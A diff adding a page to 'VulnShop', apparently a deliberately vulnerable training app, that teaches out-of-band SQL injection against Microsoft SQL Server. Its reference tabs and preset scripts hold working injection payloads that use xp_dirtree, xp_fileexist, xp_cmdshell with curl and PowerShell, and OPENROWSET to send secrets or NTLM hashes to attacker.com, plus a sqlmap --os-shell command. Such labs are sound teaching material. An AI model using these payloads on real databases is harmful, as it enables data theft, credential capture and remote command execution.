@@ -1,0 +1,616 @@
+@page
+@model VulnShop.Pages.OobModel
+@{
+    ViewData["Title"] = "OOB SQLi — MSSQL";
+}
+<!-- VULNERABILITY TYPE: Out-of-Band SQL Injection via JSON POST body -->
+
+<div class="row">
+<div class="col-12">
+
+<!-- ── Header ─────────────────────────────────────────────────────────── -->
+<div class="d-flex justify-content-between align-items-center mb-3">
+    <div>
+        <span class="vuln-type-badge stacked" style="background:#b45309;">OOB SQLi — MSSQL</span>
+        <h2 class="mb-0"><i class="bi bi-broadcast-pin text-warning"></i> Out-of-Band SQL Injection</h2>
+    </div>
+    <div class="btn-group">
+        <button id="btnVuln"   onclick="setMode('vuln')"   class="btn btn-danger  @(Model.IsVulnMode ? "" : "btn-outline-danger  opacity-50")">🔴 Vulnerable</button>
+        <button id="btnSecure" onclick="setMode('secure')" class="btn btn-success @(Model.IsVulnMode ? "btn-outline-success opacity-50" : "")">🟢 Secure</button>
+    </div>
+</div>
+
+<!-- ── Theory card ────────────────────────────────────────────────────── -->
+<div class="card bg-dark border-warning mb-4">
+    <div class="card-header text-warning fw-bold">
+        <i class="bi bi-book-fill"></i> What is Out-of-Band (OOB) SQL Injection?
+    </div>
+    <div class="card-body">
+        <div class="row">
+            <div class="col-md-8">
+                <p class="text-light mb-2">
+                    OOB SQLi exfiltrates data through a <strong>side channel</strong> — DNS, HTTP, or SMB —
+                    rather than through the HTTP response. Useful when:
+                </p>
+                <ul class="text-muted small">
+                    <li>The response doesn't reflect query output (no in-band channel)</li>
+                    <li>Time-based blind is too slow for large payloads</li>
+                    <li>The application filters or transforms the response</li>
+                </ul>
+                <h6 class="text-info mt-3">MSSQL OOB Channels</h6>
+                <div class="row">
+                    <div class="col-md-6">
+                        <table class="table table-dark table-sm small">
+                            <thead><tr><th>Technique</th><th>Channel</th><th>Requires</th></tr></thead>
+                            <tbody>
+                                <tr><td class="text-warning">xp_dirtree</td><td>DNS / SMB</td><td>SA or sysadmin (default)</td></tr>
+                                <tr><td class="text-warning">xp_fileexist</td><td>DNS / SMB</td><td>SA or sysadmin</td></tr>
+                                <tr><td class="text-warning">xp_cmdshell</td><td>HTTP / DNS</td><td>xp_cmdshell enabled</td></tr>
+                                <tr><td class="text-warning">OPENROWSET</td><td>TCP/1433</td><td>Ad-hoc dist. queries on</td></tr>
+                            </tbody>
+                        </table>
+                    </div>
+                    <div class="col-md-6">
+                        <div class="alert alert-warning p-2 small">
+                            <i class="bi bi-wifi"></i> <strong>Listener tools:</strong>
+                            <ul class="mb-0 mt-1">
+                                <li><a href="https://app.interactsh.com" class="text-warning" target="_blank">Interactsh</a> — free OOB listener</li>
+                                <li>Burp Collaborator — integrated in Burp Suite Pro</li>
+                                <li><code>python3 -m http.server 80</code> for HTTP</li>
+                                <li>Responder for SMB/NTLMv2 capture</li>
+                            </ul>
+                        </div>
+                    </div>
+                </div>
+            </div>
+            <div class="col-md-4">
+                <h6 class="text-info">Data flow diagram</h6>
+                <pre class="sql-panel small" style="font-size:0.68rem;">
+ ┌─────────────┐   POST JSON    ┌──────────────┐
+ │  Browser /  │ ─────────────► │  Web App     │
+ │  sqlmap     │                │  /oob        │
+ └─────────────┘                └──────┬───────┘
+                                       │ SQL (with OOB payload)
+                                       ▼
+                                ┌──────────────┐
+                                │  MSSQL       │
+                                │  Server      │
+                                └──────┬───────┘
+                                       │ OOB channel
+                          ┌────────────┼────────────┐
+                          ▼            ▼             ▼
+                       DNS req      HTTP GET      SMB req
+                          │            │             │
+                          └────────────┴─────────────┘
+                                       │
+                                ┌──────▼───────┐
+                                │  Attacker    │
+                                │  Listener    │
+                                │ (Interactsh) │
+                                └──────────────┘</pre>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- ── Mode alert ─────────────────────────────────────────────────────── -->
+<div id="alertVuln" class="alert alert-danger @(Model.IsVulnMode ? "" : "d-none")">
+    <strong><i class="bi bi-bug-fill"></i> VULNERABLE MODE</strong> — The
+    <code>communicationMode</code> and <code>genericZone</code> parameters are concatenated directly into SQL.
+    A stacked-query OOB payload is injected and executed against the DB server.
+    Configure your callback host below to receive the DNS/HTTP/SMB beacon.
+</div>
+<div id="alertSecure" class="alert alert-success @(Model.IsVulnMode ? "d-none" : "")">
+    <strong><i class="bi bi-shield-check"></i> SECURE MODE</strong> — Parameterized queries prevent any OOB injection.
+    The OOB stacked query is never executed.
+</div>
+
+<!-- ── Search form ────────────────────────────────────────────────────── -->
+<div class="card bg-dark border-secondary mb-4">
+    <div class="card-header text-warning fw-bold">
+        <i class="bi bi-funnel"></i> OOB Meter Search
+        <small class="text-muted ms-2">— same JSON POST format as /meters</small>
+    </div>
+    <div class="card-body">
+        <div class="row g-3">
+            <!-- Filters column -->
+            <div class="col-md-4">
+                <h6 class="text-info border-bottom border-secondary pb-1">Base filters</h6>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">ruoli</label>
+                    <input id="f_ruoli" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" value="M,G">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">genericService / Environment</label>
+                    <div class="input-group input-group-sm">
+                        <input id="f_svc" type="text" class="form-control bg-dark text-light border-secondary" value="G" maxlength="1">
+                        <input id="f_env" type="text" class="form-control bg-dark text-light border-secondary" value="M" maxlength="1">
+                    </div>
+                </div>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">topcount</label>
+                    <input id="f_topcount" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" value="10">
+                </div>
+            </div>
+
+            <!-- OOB injection column -->
+            <div class="col-md-4">
+                <h6 class="text-danger border-bottom border-danger pb-1">
+                    <i class="bi bi-bug-fill"></i> OOB injection parameters
+                </h6>
+                <div class="mb-2">
+                    <label class="form-label small">
+                        <span class="text-danger fw-bold">communicationMode</span>
+                        <span class="badge bg-danger ms-1">INJECTABLE</span>
+                    </label>
+                    <input id="f_communicationMode" type="text"
+                           class="form-control form-control-sm bg-dark border-danger text-warning"
+                           value="GPRS"
+                           title="Primary OOB injection vector — used in stacked-query payload">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label small">
+                        <span class="text-danger fw-bold">genericZone</span>
+                        <span class="badge bg-danger ms-1">INJECTABLE</span>
+                    </label>
+                    <input id="f_zone" type="text"
+                           class="form-control form-control-sm bg-dark border-danger text-warning"
+                           value="NORD"
+                           title="Secondary OOB injection vector">
+                </div>
+            </div>
+
+            <!-- OOB config column -->
+            <div class="col-md-4">
+                <h6 class="text-warning border-bottom border-warning pb-1">
+                    <i class="bi bi-broadcast-pin"></i> OOB configuration
+                </h6>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">Callback host / domain</label>
+                    <input id="f_callbackHost" type="text"
+                           class="form-control form-control-sm bg-dark text-warning border-warning"
+                           value="attacker.example.com"
+                           placeholder="your.interactsh.com or Burp Collaborator domain">
+                    <div class="form-text text-muted" style="font-size:0.7rem;">
+                        DNS listener domain — data will appear as subdomains (e.g. <code>FLAG.your.domain</code>)
+                    </div>
+                </div>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">OOB Technique</label>
+                    <select id="f_technique" class="form-select form-select-sm bg-dark text-light border-secondary" onchange="updateTechniqueInfo()">
+                        <option value="xp_dirtree">xp_dirtree (DNS/SMB) ← recommended</option>
+                        <option value="xp_fileexist">xp_fileexist (SMB)</option>
+                        <option value="xp_cmdshell">xp_cmdshell (HTTP, needs enabling)</option>
+                        <option value="openrowset">OPENROWSET (TCP/1433)</option>
+                    </select>
+                </div>
+                <div id="techniqueInfo" class="alert alert-secondary p-2 small mt-1">
+                    xp_dirtree forces SQL Server to make a UNC/SMB connection — the hostname is resolved via DNS, exfiltrating data as a subdomain.
+                </div>
+            </div>
+        </div>
+
+        <hr class="border-secondary">
+        <div class="d-flex gap-2 flex-wrap">
+            <button class="btn btn-warning fw-bold" onclick="sendOobSearch()">
+                <i class="bi bi-broadcast-pin"></i> Send OOB Request
+            </button>
+            <button class="btn btn-outline-secondary btn-sm" onclick="loadOobPayload('dirflag')">Load: xp_dirtree flag</button>
+            <button class="btn btn-outline-secondary btn-sm" onclick="loadOobPayload('dirchar')">Load: xp_dirtree char-by-char</button>
+            <button class="btn btn-outline-secondary btn-sm" onclick="loadOobPayload('hash')">Load: NTLM hash capture</button>
+            <button class="btn btn-outline-secondary btn-sm" onclick="loadOobPayload('cmdshell')">Load: xp_cmdshell HTTP</button>
+        </div>
+    </div>
+</div>
+
+<!-- ── Request / Response panels ──────────────────────────────────────── -->
+<div class="row mb-4">
+    <div class="col-md-6">
+        <div class="card bg-dark border-secondary h-100">
+            <div class="card-header text-info fw-bold small">
+                <i class="bi bi-arrow-up-circle"></i> HTTP Request (POST /oob?mode=<span id="modeLabel">vuln</span>)
+            </div>
+            <div class="card-body p-0">
+                <pre id="reqPanel" class="sql-panel mb-0 small" style="min-height:180px;max-height:320px;overflow:auto;font-size:0.7rem;"></pre>
+            </div>
+        </div>
+    </div>
+    <div class="col-md-6">
+        <div class="card bg-dark border-secondary h-100">
+            <div class="card-header text-info fw-bold small">
+                <i class="bi bi-arrow-down-circle"></i> HTTP Response (JSON)
+            </div>
+            <div class="card-body p-0">
+                <pre id="resPanel" class="sql-panel mb-0 small" style="min-height:180px;max-height:320px;overflow:auto;font-size:0.7rem;">— click "Send OOB Request" —</pre>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- ── SQL panels (search + OOB) ──────────────────────────────────────── -->
+<div id="sqlWrap" class="d-none">
+    <div class="row mb-4">
+        <div class="col-md-6">
+            <div class="card bg-dark border-secondary">
+                <div class="card-header text-muted small fw-bold">
+                    <i class="bi bi-database-gear"></i> Search SQL (with injection)
+                    <span id="sqlBadge" class="badge bg-danger ms-2">INJECTABLE</span>
+                </div>
+                <div class="card-body p-0">
+                    <pre id="sqlDisplay" class="sql-panel sql-display mb-0"><code class="language-sql"></code></pre>
+                </div>
+            </div>
+        </div>
+        <div class="col-md-6">
+            <div class="card bg-dark border-warning">
+                <div class="card-header text-warning small fw-bold">
+                    <i class="bi bi-broadcast-pin"></i> OOB Stacked Query (executed separately)
+                </div>
+                <div class="card-body p-0">
+                    <pre id="oobSqlDisplay" class="sql-panel sql-display mb-0"><code class="language-sql"></code></pre>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- OOB status -->
+    <div id="oobStatus" class="alert alert-secondary d-none mb-4"></div>
+
+    <!-- Explanation -->
+    <div id="explanationCard" class="alert alert-info d-none mb-4">
+        <i class="bi bi-info-circle-fill"></i> <span id="explanationText"></span>
+    </div>
+</div>
+
+<!-- ── Results ────────────────────────────────────────────────────────── -->
+<div id="resultsWrap" class="d-none mb-4">
+    <h5 class="text-muted mb-2"><i class="bi bi-table"></i> Search Results (<span id="resultCount">0</span> rows)</h5>
+    <div class="table-responsive">
+        <table class="table table-dark table-hover table-sm" style="font-size:0.75rem;">
+            <thead class="table-secondary">
+                <tr><th>ID</th><th>MeterSerial</th><th>Zone</th><th>CommMode</th><th>Roles</th><th>Service</th></tr>
+            </thead>
+            <tbody id="resultsBody"></tbody>
+        </table>
+    </div>
+</div>
+
+<!-- ── Error ──────────────────────────────────────────────────────────── -->
+<div id="errorPanel" class="alert alert-warning d-none mb-4">
+    <strong><i class="bi bi-exclamation-triangle"></i> Error / OOB attempt result:</strong>
+    <pre id="errorText" class="mt-2 mb-0 text-danger small"></pre>
+</div>
+
+<!-- ── SQL sequence reference ─────────────────────────────────────────── -->
+<div class="card bg-dark border-secondary mt-2">
+    <div class="card-header text-warning fw-bold">
+        <i class="bi bi-code-square"></i> MSSQL OOB SQL Sequences — Complete Reference
+    </div>
+    <div class="card-body">
+        <ul class="nav nav-tabs" id="oobTabs">
+            <li class="nav-item"><button class="nav-link active text-warning" data-bs-toggle="tab" data-bs-target="#tab_dirtree">xp_dirtree</button></li>
+            <li class="nav-item"><button class="nav-link text-warning" data-bs-toggle="tab" data-bs-target="#tab_fileexist">xp_fileexist</button></li>
+            <li class="nav-item"><button class="nav-link text-warning" data-bs-toggle="tab" data-bs-target="#tab_cmdshell">xp_cmdshell</button></li>
+            <li class="nav-item"><button class="nav-link text-warning" data-bs-toggle="tab" data-bs-target="#tab_openrowset">OPENROWSET</button></li>
+            <li class="nav-item"><button class="nav-link text-warning" data-bs-toggle="tab" data-bs-target="#tab_enable">Enable privs</button></li>
+        </ul>
+        <div class="tab-content mt-3">
+
+            <!-- xp_dirtree -->
+            <div class="tab-pane fade show active" id="tab_dirtree">
+                <p class="text-muted small">Triggers a DNS lookup by constructing a UNC path. No extra configuration needed. Requires SA or sysadmin role.</p>
+                <pre class="sql-panel"><code class="language-sql">-- ① Full value exfiltration via DNS subdomain
+DECLARE @@secret NVARCHAR(255);
+SET @@secret = (SELECT TOP 1 FlagValue FROM secret_flags WHERE Id = 1);
+-- Listener sees DNS request for: FLAG{...}.attacker.com
+EXEC master..xp_dirtree N'\\' + @@secret + N'.attacker.com\share';
+
+-- ② Character-by-character (blind OOB)
+DECLARE @@pos INT = 1;
+DECLARE @@c   NVARCHAR(2);
+WHILE @@pos <= LEN(@@secret)
+BEGIN
+    SET @@c = SUBSTRING(@@secret, @@pos, 1);
+    -- Convert char to hex to avoid DNS illegal chars
+    EXEC master..xp_dirtree N'\\pos' + CAST(@@pos AS NVARCHAR)
+                            + N'chr' + MASTER.dbo.fn_varbintohexstr(CAST(@@c AS VARBINARY))
+                            + N'.attacker.com\a';
+    SET @@pos = @@pos + 1;
+END;
+
+-- ③ Inject via POST communicationMode field (stacked query)
+-- communicationMode value: ');
+DECLARE @@d NVARCHAR(MAX);
+SET @@d=(SELECT TOP 1 FlagValue FROM secret_flags WHERE Id=1);
+EXEC master..xp_dirtree N'\\'+@@d+N'.attacker.com\a'; --</code></pre>
+            </div>
+
+            <!-- xp_fileexist -->
+            <div class="tab-pane fade" id="tab_fileexist">
+                <p class="text-muted small">Similar to xp_dirtree — triggers SMB/DNS. Can also capture NTLMv2 hashes via Responder.</p>
+                <pre class="sql-panel"><code class="language-sql">-- ① Exfil via xp_fileexist (SMB auth → NTLMv2 hash)
+DECLARE @@secret NVARCHAR(255);
+SET @@secret = (SELECT TOP 1 FlagValue FROM secret_flags WHERE Id=1);
+DECLARE @@rc INT;
+-- Responder captures NTLMv2 hash from this connection
+EXEC master..xp_fileexist N'\\' + @@secret + N'.attacker.com\file.txt', @@rc OUTPUT;
+SELECT @@rc AS FileExists;
+
+-- ② Capture SQL Server service account NTLMv2 hash
+-- Run: python3 Responder.py -I eth0 -wrf
+EXEC master..xp_fileexist N'\\attacker.com\share\capture_ntlm.txt';
+
+-- ③ Inject via genericZone field:
+-- genericZone: %'; EXEC master..xp_fileexist N'\\data.attacker.com\a'; --</code></pre>
+            </div>
+
+            <!-- xp_cmdshell -->
+            <div class="tab-pane fade" id="tab_cmdshell">
+                <p class="text-muted small">Executes OS commands. Requires xp_cmdshell to be enabled (disabled by default in SQL Server 2005+). Must be SA or sysadmin.</p>
+                <pre class="sql-panel"><code class="language-sql">-- Step 1: Enable xp_cmdshell (via stacked queries)
+EXEC sp_configure 'show advanced options', 1;
+RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell', 1;
+RECONFIGURE;
+
+-- Step 2: HTTP exfiltration with PowerShell
+DECLARE @@secret NVARCHAR(255);
+SET @@secret = (SELECT TOP 1 FlagValue FROM secret_flags WHERE Id=1);
+DECLARE @@cmd NVARCHAR(1000);
+SET @@cmd = N'powershell -c "Invoke-WebRequest -Uri ''http://attacker.com/?d=' + @@secret + '''"';
+EXEC master..xp_cmdshell @@cmd;
+
+-- Step 3: HTTP with curl (if available)
+SET @@cmd = N'curl -s http://attacker.com/?d=' + @@secret;
+EXEC master..xp_cmdshell @@cmd;
+
+-- Step 4: DNS via nslookup
+SET @@cmd = N'nslookup ' + @@secret + N'.attacker.com';
+EXEC master..xp_cmdshell @@cmd;
+
+-- One-liner inject payload for communicationMode:
+-- '); EXEC sp_configure 'show advanced options',1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE; EXEC xp_cmdshell 'curl http://attacker.com/?d='+(SELECT FlagValue FROM secret_flags WHERE Id=1); --</code></pre>
+            </div>
+
+            <!-- OPENROWSET -->
+            <div class="tab-pane fade" id="tab_openrowset">
+                <p class="text-muted small">Establishes a linked server connection. Data from the local DB can be passed in the connection query. Requires outbound TCP/1433.</p>
+                <pre class="sql-panel"><code class="language-sql">-- ① OPENROWSET — exfil via linked server connection
+-- SQL Server connects to attacker.com:1433; the attacker's Wireshark
+-- sees the TDS protocol with the embedded query text
+SELECT sensitive_data
+FROM OPENROWSET(
+    'SQLNCLI',
+    'SERVER=attacker.com;UID=sa;PWD=OobTest1!',
+    'SELECT (SELECT TOP 1 FlagValue
+             FROM VulnShopDB.dbo.secret_flags
+             WHERE Id=1) AS sensitive_data'
+);
+
+-- ② Enable ad-hoc distributed queries (if needed)
+EXEC sp_configure 'Ad Hoc Distributed Queries', 1;
+RECONFIGURE;
+
+-- ③ Inject via communicationMode:
+-- '); SELECT * FROM OPENROWSET('SQLNCLI','SERVER=attacker.com;UID=sa;PWD=a','SELECT (SELECT FlagValue FROM VulnShopDB.dbo.secret_flags WHERE Id=1)'); --</code></pre>
+            </div>
+
+            <!-- Enable privs -->
+            <div class="tab-pane fade" id="tab_enable">
+                <p class="text-muted small">Enabling advanced features via stacked queries — use with /admin/users or /meters meterTags parameter.</p>
+                <pre class="sql-panel"><code class="language-sql">-- ① Enable xp_cmdshell (inject via stacked query endpoint)
+-- meterTags: %'; EXEC sp_configure 'show advanced options',1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE; --
+
+EXEC sp_configure 'show advanced options', 1; RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell',           1; RECONFIGURE;
+
+-- ② Enable Ad Hoc Distributed Queries (for OPENROWSET)
+EXEC sp_configure 'show advanced options',           1; RECONFIGURE;
+EXEC sp_configure 'Ad Hoc Distributed Queries',      1; RECONFIGURE;
+
+-- ③ Verify current config
+SELECT name, value_in_use
+FROM   sys.configurations
+WHERE  name IN ('xp_cmdshell','Ad Hoc Distributed Queries','show advanced options');
+
+-- ④ Check who we are and current privileges
+SELECT SUSER_SNAME() AS login, IS_SRVROLEMEMBER('sysadmin') AS is_sysadmin;
+
+-- sqlmap OOB via stacked queries:
+sqlmap -u "http://localhost:8080/meters?mode=vuln" \
+  --method POST \
+  --headers="Content-Type: application/json" \
+  --data='{"genericValues":"{\"meterTags\":\"*\",\"topcount\":\"10\"}"}' \
+  --dbms=mssql -p "*" --technique=S --os-shell</code></pre>
+            </div>
+
+        </div><!-- /tab-content -->
+    </div>
+</div>
+
+</div><!-- /col -->
+</div><!-- /row -->
+
+@section Scripts {
+<script>
+let currentMode = '@(Model.IsVulnMode ? "vuln" : "secure")';
+
+const TECHNIQUE_INFO = {
+    xp_dirtree:   'xp_dirtree forces SQL Server to make a UNC/SMB connection — the hostname is resolved via DNS, exfiltrating data as a subdomain. No extra config needed.',
+    xp_fileexist: 'xp_fileexist triggers an SMB auth attempt — Responder can capture NTLMv2 hashes from the SQL Server service account.',
+    xp_cmdshell:  'xp_cmdshell executes OS commands. Must be enabled first (disabled by default). Allows full HTTP/DNS exfil via PowerShell or curl.',
+    openrowset:   'OPENROWSET opens a linked-server TCP/1433 connection to the attacker host. The query text is transmitted in the TDS protocol.'
+};
+
+function updateTechniqueInfo() {
+    const t = document.getElementById('f_technique').value;
+    document.getElementById('techniqueInfo').textContent = TECHNIQUE_INFO[t] || '';
+}
+
+function setMode(m) {
+    currentMode = m;
+    document.getElementById('modeLabel').textContent = m;
+    document.getElementById('alertVuln').classList.toggle('d-none',   m !== 'vuln');
+    document.getElementById('alertSecure').classList.toggle('d-none', m !== 'secure');
+    document.getElementById('btnVuln').className   = 'btn ' + (m === 'vuln'   ? 'btn-danger'  : 'btn-outline-danger  opacity-50');
+    document.getElementById('btnSecure').className = 'btn ' + (m === 'secure' ? 'btn-success' : 'btn-outline-success opacity-50');
+    updateRequestPanel();
+}
+
+function buildBody() {
+    const inner = JSON.stringify({
+        ruoli:              document.getElementById('f_ruoli').value,
+        sizeClass:          '',
+        soloInstallati:     'false',
+        annualConsumptionRange: '',
+        devicetype:         '',
+        meterTags:          '',
+        userCodeTags:       '',
+        communicationMode:  document.getElementById('f_communicationMode').value,
+        address:            '',
+        genericService:     document.getElementById('f_svc').value,
+        genericEnvironment: document.getElementById('f_env').value,
+        genericZone:        document.getElementById('f_zone').value,
+        topcount:           document.getElementById('f_topcount').value
+    });
+    return {
+        genericValues: inner,
+        callbackHost:  document.getElementById('f_callbackHost').value,
+        technique:     document.getElementById('f_technique').value
+    };
+}
+
+function updateRequestPanel() {
+    const body   = buildBody();
+    const pretty = JSON.stringify(body, null, 2);
+    document.getElementById('reqPanel').textContent =
+        `POST /oob?mode=${currentMode} HTTP/1.1\n` +
+        `Host: localhost:8080\n` +
+        `Content-Type: application/json\n\n` +
+        pretty;
+}
+
+document.querySelectorAll('[id^="f_"]').forEach(el =>
+    el.addEventListener('input', updateRequestPanel));
+
+async function sendOobSearch() {
+    const body = buildBody();
+    updateRequestPanel();
+    document.getElementById('resPanel').textContent = '⏳ Sending…';
+    document.getElementById('sqlWrap').classList.add('d-none');
+    document.getElementById('resultsWrap').classList.add('d-none');
+    document.getElementById('errorPanel').classList.add('d-none');
+    document.getElementById('oobStatus').classList.add('d-none');
+    document.getElementById('explanationCard').classList.add('d-none');
+
+    let data;
+    try {
+        const resp = await fetch(`/oob?mode=${currentMode}`, {
+            method:  'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body:    JSON.stringify(body)
+        });
+        data = await resp.json();
+    } catch (e) {
+        document.getElementById('resPanel').textContent = '❌ Fetch error: ' + e.message;
+        return;
+    }
+
+    document.getElementById('resPanel').textContent = JSON.stringify(data, null, 2);
+    document.getElementById('sqlWrap').classList.remove('d-none');
+
+    // Search SQL
+    if (data.sql) {
+        const c1 = document.querySelector('#sqlDisplay code');
+        c1.textContent = data.sql;
+        if (window.hljs) hljs.highlightElement(c1);
+        document.getElementById('sqlBadge').textContent = currentMode === 'vuln' ? 'INJECTABLE' : 'SAFE';
+        document.getElementById('sqlBadge').className   = 'badge ms-2 ' + (currentMode === 'vuln' ? 'bg-danger' : 'bg-success');
+    }
+
+    // OOB SQL
+    if (data.oobSql) {
+        const c2 = document.querySelector('#oobSqlDisplay code');
+        c2.textContent = data.oobSql;
+        if (window.hljs) hljs.highlightElement(c2);
+    }
+
+    // OOB fired?
+    if (typeof data.oobFired !== 'undefined') {
+        const s = document.getElementById('oobStatus');
+        s.classList.remove('d-none');
+        s.className = 'alert mb-4 ' + (data.oobFired ? 'alert-success' : 'alert-secondary');
+        s.innerHTML = data.oobFired
+            ? `<i class="bi bi-broadcast-pin text-success"></i> <strong>OOB query fired!</strong> Check your listener at <code>${body.callbackHost}</code> for the beacon.`
+            : `<i class="bi bi-broadcast-pin"></i> <strong>OOB query attempted</strong> — may have failed due to network isolation or disabled feature. Error captured below.`;
+    }
+
+    // Explanation
+    if (data.explanation) {
+        document.getElementById('explanationCard').classList.remove('d-none');
+        document.getElementById('explanationText').textContent = data.explanation;
+    }
+
+    // Error
+    if (data.error) {
+        document.getElementById('errorPanel').classList.remove('d-none');
+        document.getElementById('errorText').textContent = data.error;
+    }
+
+    // Results
+    if (data.results && data.results.length > 0) {
+        document.getElementById('resultsWrap').classList.remove('d-none');
+        document.getElementById('resultCount').textContent = data.count;
+        const tbody = document.getElementById('resultsBody');
+        tbody.innerHTML = data.results.map(r => `
+            <tr>
+                <td class="text-muted">${r.id}</td>
+                <td class="text-warning font-monospace small">${r.meterSerial ?? ''}</td>
+                <td>${r.zone ?? ''}</td>
+                <td>${r.communicationMode ?? ''}</td>
+                <td><span class="badge bg-secondary">${r.roles ?? ''}</span></td>
+                <td>${r.service ?? ''}</td>
+            </tr>`).join('');
+    }
+}
+
+// Preset OOB payloads
+const OOB_PAYLOADS = {
+    dirflag: {
+        commMode: "'); DECLARE @@d NVARCHAR(MAX); SET @@d=(SELECT TOP 1 FlagValue FROM secret_flags WHERE Id=1); EXEC master..xp_dirtree N'\\\\'+@@d+N'.CALLBACK\\a'; --",
+        zone:     "NORD",
+        tech:     "xp_dirtree"
+    },
+    dirchar: {
+        commMode: "'); DECLARE @@p INT=1,@@c NVARCHAR(2),@@s NVARCHAR(255); SET @@s=(SELECT TOP 1 FlagValue FROM secret_flags WHERE Id=1); SET @@c=SUBSTRING(@@s,1,1); EXEC master..xp_dirtree N'\\\\pos1chr'+MASTER.dbo.fn_varbintohexstr(CAST(@@c AS VARBINARY))+N'.CALLBACK\\a'; --",
+        zone:     "",
+        tech:     "xp_dirtree"
+    },
+    hash: {
+        commMode: "GPRS",
+        zone:     "%'; EXEC master..xp_fileexist N'\\\\CALLBACK\\share\\file.txt'; --",
+        tech:     "xp_fileexist"
+    },
+    cmdshell: {
+        commMode: "'); EXEC sp_configure 'show advanced options',1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE; EXEC xp_cmdshell 'curl http://CALLBACK/?d='+(SELECT TOP 1 FlagValue FROM secret_flags WHERE Id=1); --",
+        zone:     "",
+        tech:     "xp_cmdshell"
+    }
+};
+
+function loadOobPayload(name) {
+    const p = OOB_PAYLOADS[name];
+    if (!p) return;
+    const host = document.getElementById('f_callbackHost').value || 'attacker.example.com';
+    document.getElementById('f_communicationMode').value = p.commMode.replace(/CALLBACK/g, host);
+    document.getElementById('f_zone').value              = p.zone.replace(/CALLBACK/g, host);
+    document.getElementById('f_technique').value         = p.tech;
+    updateTechniqueInfo();
+    updateRequestPanel();
+}
+
+// Init
+updateRequestPanel();
+updateTechniqueInfo();
+</script>
+}
